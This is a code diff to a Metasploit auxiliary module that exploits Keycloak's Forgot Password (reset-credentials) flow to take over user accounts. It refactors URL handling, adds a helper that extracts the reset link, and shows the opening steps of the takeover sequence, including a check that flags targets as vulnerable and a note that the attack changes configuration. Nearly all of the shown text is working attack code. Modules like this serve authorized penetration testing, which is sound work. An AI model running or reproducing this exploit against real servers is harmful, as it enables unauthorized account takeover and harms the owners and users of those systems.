@@ -39,7 +39,7 @@ class MetasploitModule < Msf::Auxiliary
         'Notes' => {
           'Stability' => [CRASH_SAFE],
           'Reliability' => [],
-          'SideEffects' => [IOC_IN_LOGS, ACCOUNT_LOCKOUTS]
+          'SideEffects' => [IOC_IN_LOGS, ACCOUNT_LOCKOUTS, CONFIG_CHANGES]
         }
       )
     )
@@ -58,8 +58,12 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def base_url
-    vhost = datastore['VHOST'].to_s.empty? ? rhost : datastore['VHOST']
-    "#{ssl ? 'https' : 'http'}://#{vhost}:#{rport}"
+    full_uri('', vhost_uri: !datastore['VHOST'].to_s.empty?).delete_suffix('/')
+  end
+
+  def reset_credentials_link(html)
+    reset_path = Regexp.escape(normalize_uri(target_uri.path, 'realms', datastore['REALM'], 'login-actions', 'reset-credentials'))
+    html.to_s[%r{href="(#{reset_path}[^\"]*)"}, 1]&.gsub('&amp;', '&')
   end
 
   def redirect_uri
@@ -159,7 +163,7 @@ class MetasploitModule < Msf::Auxiliary
       return Exploit::CheckCode::Unknown("Unexpected reply (HTTP #{res.code}); check REALM and CLIENT_ID")
     end
 
-    if res.body =~ %r{href="/realms/[^"]*reset-credentials[^"]*"}
+    if reset_credentials_link(res.body)
       Exploit::CheckCode::Detected('reset-credentials flow is enabled; run to confirm the takeover (Keycloak does not disclose its version remotely)')
     else
       Exploit::CheckCode::Safe('Keycloak is reachable but the reset-credentials (Forgot Password) flow is disabled')
@@ -172,11 +176,11 @@ class MetasploitModule < Msf::Auxiliary
 
     res = auth_request
     fail_with(Failure::Unreachable, 'No response from the Keycloak authentication endpoint') unless res
-    link = res.body.to_s[%r{href="(/realms/[^"]*reset-credentials[^"]*)"}, 1]
+    link = reset_credentials_link(res.body)
     fail_with(Failure::NotVulnerable, 'No reset-credentials link on the login page (Forgot Password is disabled)') unless link
 
     # 1) open the reset flow and remember its URL for the sticky-note re-render
-    res = step(http_send('GET', link.gsub('&amp;', '&')))
+    res = step(http_send('GET', link))
     reset_url = @last
 
     # 2) switch to "try another way" so Keycloak renders the credential selector
